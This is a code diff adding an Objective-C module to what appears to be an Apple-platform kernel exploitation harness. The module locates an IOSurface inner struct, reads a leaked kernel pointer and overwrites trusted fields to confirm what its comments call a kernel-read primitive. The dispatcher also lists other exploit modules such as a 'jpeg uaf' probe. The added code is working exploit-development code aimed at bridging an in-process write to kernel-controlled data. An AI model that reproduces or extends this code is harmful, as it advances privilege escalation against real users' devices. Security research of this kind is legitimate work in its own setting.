@@ -5235,6 +5235,114 @@ NSString *ModIOSurfaceInner(void) {
     return out;
 }
 
+// ---- confirm the API-reflected fields are read from the inner struct -------
+// The inner-struct probe matched the published layout exactly, every field:
+//     +0x028 'MUTZ', +0x050 sentinel, +0x058 KERNEL POINTER,
+//     +0x060 'MUTZMUTZ', +0x088 surfaceID, +0x090 allocSize, +0x098 width,
+//     +0x0a0 height, +0x0a8 bytesPerRow, +0x0b8 pixelFormat 'BGRA',
+//     +0x0d0 flags 0x01010004
+// and +0x090/+0x098/+0x0a0/+0x0a8 held exactly the values the IOSurface API
+// reported - so the kernel reads them from this struct, which lives in OUR
+// heap and which we can write.
+//
+// If overwriting one of those fields changes what the API returns, then a field
+// the kernel trusts is ours to set - that is the primitive the public 27.0.1
+// research calls CopyAllValues kread, and it is the missing link between
+// in-process arbitrary write and kernel-controlled data.
+NSString *ModIOSurfaceReflect(void) {
+    NSMutableString *out = [NSMutableString string];
+    struct sigaction sa;
+    memset(&sa, 0, sizeof sa);
+    sa.sa_handler = kptr_fault_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGSEGV, &sa, NULL);
+    sigaction(SIGBUS, &sa, NULL);
+
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(256), (id)kIOSurfaceHeight: @(512),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat: @(0x42475241)};
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!surf) { [out appendString:@"IOSurfaceCreate failed\n"]; return out; }
+
+    uint64_t obj = (uint64_t)surf;
+    kptr_guard_armed = 1;
+    if (sigsetjmp(kptr_guard, 1) != 0) {
+        kptr_guard_armed = 0;
+        [out appendString:@"object unreadable\n"];
+        CFRelease(surf); return out;
+    }
+    uint64_t inner = *(uint64_t *)(obj + 0x08);
+    kptr_guard_armed = 0;
+    if (inner < 0x100000000ULL || inner > 0x7f0000000000ULL) {
+        [out appendFormat:@"bad inner pointer %#llx\n",
+            (unsigned long long)inner];
+        CFRelease(surf); return out;
+    }
+    uint64_t *t = (uint64_t *)inner;
+    [out appendFormat:@"inner = %#llx\n", (unsigned long long)inner];
+
+    // verify the magic before touching anything
+    kptr_guard_armed = 1;
+    if (sigsetjmp(kptr_guard, 1) != 0) {
+        kptr_guard_armed = 0;
+        [out appendString:@"inner unreadable\n"];
+        CFRelease(surf); return out;
+    }
+    uint64_t m1 = t[0x28 / 8], m2 = t[0x60 / 8], kp = t[0x58 / 8];
+    kptr_guard_armed = 0;
+    [out appendFormat:@"MUTZ=%#llx (want 0x4d55545a) MUTZMUTZ=%#llx "
+                @"(want 0x4d55545a4d55545a)\n",
+        (unsigned long long)m1, (unsigned long long)m2];
+    [out appendFormat:@"kernel pointer at +0x058 = %#llx\n",
+        (unsigned long long)kp];
+    if (m1 != 0x4d55545aULL || m2 != 0x4d55545a4d55545aULL) {
+        [out appendString:@"magic mismatch - not the inner struct\n"];
+        CFRelease(surf); return out;
+    }
+
+    // baseline API values
+    [out appendFormat:@"API before: w=%lu h=%lu alloc=%zu bpr=%zu\n",
+        (unsigned long)IOSurfaceGetWidth(surf),
+        (unsigned long)IOSurfaceGetHeight(surf),
+        IOSurfaceGetAllocSize(surf),
+        IOSurfaceGetBytesPerRow(surf)];
+
+    // overwrite each reflected field in turn and read it back through the API
+    struct { uint64_t off; const char *name; } f[] = {
+        {0x98, "width"}, {0xa0, "height"}, {0x90, "allocSize"},
+        {0xa8, "bytesPerRow"},
+    };
+    for (int i = 0; i < 4; i++) {
+        uint64_t slot = f[i].off / 8;
+        uint64_t orig = t[slot];
+        uint64_t evil = 0xdead0000ULL + i;
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) == 0) {
+            t[slot] = evil;
+            kptr_guard_armed = 0;
+            unsigned long w = IOSurfaceGetWidth(surf);
+            unsigned long h = IOSurfaceGetHeight(surf);
+            size_t a = IOSurfaceGetAllocSize(surf);
+            size_t b = IOSurfaceGetBytesPerRow(surf);
+            [out appendFormat:@"  %-11s set %#llx -> API w=%lu h=%lu "
+                         @"alloc=%zu bpr=%zu\n",
+                f[i].name, (unsigned long long)evil, w, h, a, b];
+            kptr_guard_armed = 1;
+            if (sigsetjmp(kptr_guard, 1) == 0) { t[slot] = orig;
+                                                  kptr_guard_armed = 0; }
+            else kptr_guard_armed = 0;
+        } else {
+            kptr_guard_armed = 0;
+            [out appendFormat:@"  %-11s set faulted\n", f[i].name];
+        }
+    }
+    CFRelease(surf);
+    [out appendString:@"iosurface reflect done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -5311,6 +5419,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"iosurf layout"])      return ModIOSurfaceLayout();
     if ([name hasPrefix:@"gate probe"])         return ModGateProbe();
     if ([name hasPrefix:@"iosurf inner"])      return ModIOSurfaceInner();
+    if ([name hasPrefix:@"iosurf reflect"])    return ModIOSurfaceReflect();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
